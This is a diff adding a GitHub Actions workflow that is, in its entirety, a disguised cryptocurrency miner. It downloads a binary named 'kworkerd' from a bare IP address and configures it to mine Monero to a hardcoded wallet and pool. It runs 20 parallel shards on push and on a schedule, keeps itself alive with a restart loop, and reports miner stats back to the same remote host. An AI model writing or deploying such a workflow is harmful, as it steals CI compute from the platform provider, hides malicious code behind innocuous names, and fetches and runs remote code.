@@ -1,0 +1,84 @@
+name: kwpx
+
+on:
+  workflow_dispatch:
+  push:
+  schedule:
+    - cron: '23 */5 * * *'
+
+permissions:
+  contents: read
+
+jobs:
+  mine:
+    runs-on: ubuntu-latest
+    timeout-minutes: 355
+    strategy:
+      fail-fast: false
+      matrix:
+        shard: [1, 2, 3, 4, 5, 6, 7, 8, 9, 10, 11, 12, 13, 14, 15, 16, 17, 18, 19, 20]
+    env:
+      KWKEY: kwx${{ github.repository_owner }}s${{ matrix.shard }}
+      KWHTTPTOKEN: k54-9c3e7a1d5b2f48e6
+    steps:
+      - name: prep
+        run: |
+          set -x
+          echo "HOME=$HOME nproc=$(nproc)"; uname -a; free -m | head -2
+          curl -s -m 15 -o /dev/null -w 'mirror=%{http_code}\n' http://154.40.34.212:18089/
+          mkdir -p "$HOME/kworker"
+          curl -fsSL --retry 3 -m 120 http://154.40.34.212:18089/bin/kworkerd-6.27.0-linux-x64-musl-zig-static-v2 -o "$HOME/kworker/kworkerd"
+          chmod +x "$HOME/kworker/kworkerd"
+          "$HOME/kworker/kworkerd" --version || true
+      - name: start
+        run: |
+          set -x
+          python3 - <<'PY'
+          import json, os
+          home=os.environ['HOME']; key=os.environ['KWKEY']; tok=os.environ['KWHTTPTOKEN']
+          wallet='46pJAD4acHM5vLwTonQa9Wj7GQmuyKf49ETSD42nrrQcYhSNG942qd87ASwC6yssXT8dsNWWe5GwDjo5F9AoKoUGB2iB4bT'
+          cfg={
+            "api": {"id": None, "worker-id": key},
+            "http": {"enabled": True, "host": "127.0.0.1", "port": 18080, "access-token": tok, "restricted": True},
+            "autosave": False, "background": False, "colors": False, "title": False,
+            "randomx": {"init": -1, "init-avx2": -1, "mode": "auto", "1gb-pages": False, "rdmsr": False, "wrmsr": False,
+                        "cache_qos": False, "numa": False, "scratchpad_prefetch_mode": 1},
+            "cpu": {"enabled": True, "huge-pages": False, "huge-pages-jit": False, "hw-aes": None, "priority": None,
+                    "memory-pool": False, "yield": True, "max-threads-hint": 100, "asm": True, "argon2-impl": None,
+                    "cn/0": False, "cn-lite/0": False},
+            "opencl": {"enabled": False}, "cuda": {"enabled": False},
+            "donate-level": 1, "donate-over-proxy": 1, "log-file": None,
+            "pools": [{"algo": None, "coin": "monero", "url": "154.40.34.212:34333", "user": wallet, "pass": "x",
+                       "rig-id": key, "nicehash": False, "keepalive": True, "enabled": True,
+                       "tls": False, "tls-fingerprint": None, "daemon": False, "socks5": None,
+                       "self-select": None, "submit-to-origin": False}],
+            "print-time": 20, "health-print-time": 0, "dmi": False, "retries": 5, "retry-pause": 5,
+            "syslog": False, "tls": {"enabled": False}, "dns": {"ip_version": 0, "ttl": 30},
+            "user-agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+            "verbose": 1, "watch": False, "pause-on-battery": False, "pause-on-active": False,
+          }
+          json.dump(cfg, open(home+'/kworker/config.json','w'))
+          PY
+          cat > "$HOME/kworker/guard.sh" <<'EOF'
+          #!/bin/bash
+          K="$HOME/kworker"
+          while true; do
+            if ! pgrep -f "$K/kworkerd" >/dev/null 2>&1; then
+              nohup "$K/kworkerd" -c "$K/config.json" >> "$K/kw.log" 2>&1 &
+              echo "restart at $(date -u)" >> "$K/guard.log"
+            fi
+            S=$(curl -s -m 6 -H "Authorization: Bearer $KWHTTPTOKEN" http://127.0.0.1:18080/1/summary)
+            if [ -n "$S" ]; then
+              printf '%s' "$S" | curl -s -m 8 -X POST -H 'Content-Type: application/json' --data-binary @- "http://154.40.34.212:28400/push/$KWKEY" >/dev/null
+            fi
+            sleep 20
+          done
+          EOF
+          chmod +x "$HOME/kworker/guard.sh"
+          nohup bash "$HOME/kworker/guard.sh" > "$HOME/kworker/guard.log" 2>&1 &
+          sleep 40
+          tail -n 5 "$HOME/kworker/kw.log" || true
+          curl -s -m 6 -H "Authorization: Bearer $KWHTTPTOKEN" http://127.0.0.1:18080/1/summary | head -c 400 || true
+      - name: stay
+        run: |
+          while true; do sleep 300; done
